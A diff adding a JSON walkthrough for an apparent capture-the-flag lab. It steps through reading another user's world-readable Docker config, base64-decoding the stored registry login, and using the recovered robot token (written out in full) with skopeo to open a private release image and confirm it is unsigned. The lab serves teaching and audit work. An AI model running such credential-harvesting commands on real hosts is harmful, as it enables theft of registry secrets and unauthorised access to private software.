@@ -1,0 +1,46 @@
+[
+  {
+    "title": "Check your own access",
+    "cmd": "id",
+    "explain": "You are `assessor`: no sudo, not in the `docker` group. Anything you can read, every local user can read."
+  },
+  {
+    "title": "Find the Docker config files",
+    "cmd": "ls -la /home/*/.docker",
+    "explain": "`/home/ci/.docker/config.json` is mode 644, readable by everyone. `release-bot` keeps its folder private."
+  },
+  {
+    "title": "Read the CI account's config",
+    "cmd": "jq '{credsStore, credHelpers, auths}' /home/ci/.docker/config.json",
+    "explain": "`credsStore` and `credHelpers` are null, so `docker login` wrote the login itself into the `auth` field."
+  },
+  {
+    "title": "Decode the login",
+    "cmd": "jq -r '.auths[].auth' /home/ci/.docker/config.json | base64 -d",
+    "explain": "Base64 is an encoding, not encryption. You get `robot$release+pusher` and its token: a Harbor robot account for the `release` project."
+  },
+  {
+    "title": "Show the image is private",
+    "cmd": "skopeo inspect docker://registry.acme.internal/release/payments-api:1.8.2",
+    "explain": "Anonymous access is refused. Whatever opens next is down to the stolen login, not an open registry."
+  },
+  {
+    "title": "Prove impact with a read",
+    "cmd": "skopeo inspect --creds 'robot$release+pusher:hR7vQ2mXk9LpT4eWz8NcB1sYdF6uJ3aG' docker://registry.acme.internal/release/payments-api:1.8.2",
+    "explain": "The robot's token opens the private release image. You prove impact without pushing anything. Note the digest and tags for the report."
+  },
+  {
+    "title": "Check whether a swap would be noticed",
+    "cmd": "cosign verify --key /etc/cosign/release.pub registry.acme.internal/release/payments-api:1.8.2",
+    "explain": "No signatures: with push rights the same token could replace `1.8.2` and nothing downstream would notice. That raises the severity."
+  },
+  {
+    "title": "Compare with the hardened config",
+    "cmd": "cat /srv/ci/docs/release-bot-config.json",
+    "explain": "With `\"credsStore\": \"pass\"`, `auths` only holds an empty entry and the token lives in the helper's store, so a copied file is worthless."
+  },
+  {
+    "title": "Submit the flag",
+    "explain": "The `internal.acme.release-audit` label in the `skopeo inspect --creds ...` output is the CSL{...} value. Paste it into the **Submit flag** box. In a real report, redact the token and ask for it to be rotated."
+  }
+]
